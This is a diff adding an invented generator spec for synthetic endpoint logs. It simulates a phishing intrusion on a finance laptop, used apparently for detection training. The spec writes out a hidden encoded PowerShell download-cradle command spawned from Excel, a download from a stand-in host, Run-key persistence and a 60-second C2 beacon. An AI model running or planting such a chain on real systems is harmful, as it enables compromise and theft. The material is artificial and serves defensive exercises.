@@ -1,0 +1,14 @@
+# Generator spec: Accra finance laptop ACC-FIN-07, 2027-05-12 08:00-17:00 UTC. Invented.
+seed: 20270512
+events: 8000
+background_processes: [chrome.exe, OUTLOOK.EXE, EXCEL.EXE, Teams.exe, svchost.exe, MsMpEng.exe, OneDrive.exe]
+attack:
+  start: "10:41:07"
+  chain:
+    - {image: "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE", file: "Invoice_May_2027.xlsm"}
+    - {image: "C:\\Windows\\System32\\cmd.exe", cmd: "cmd.exe /c powershell -nop -w hidden -enc <base64 of IEX download cradle>"}
+    - {image: "powershell.exe", dns: "cdn-invoices.example", dest: "203.0.113.88:80"}
+    - {file_created: "C:\\Users\\ama\\AppData\\Roaming\\syncsvc.exe", sha256: "generated"}
+    - {registry: "HKU\\...\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\SyncService"}
+    - {image: "syncsvc.exe", beacon: {dest: "203.0.113.88:443", interval_s: 60, jitter_pct: 10}}
+decoys: ["EXCEL.EXE opening normal files with no children", "a legitimate admin PowerShell script run by IT at 09:00 (signed, from C:\\Program Files\\KFL\\scripts)"]
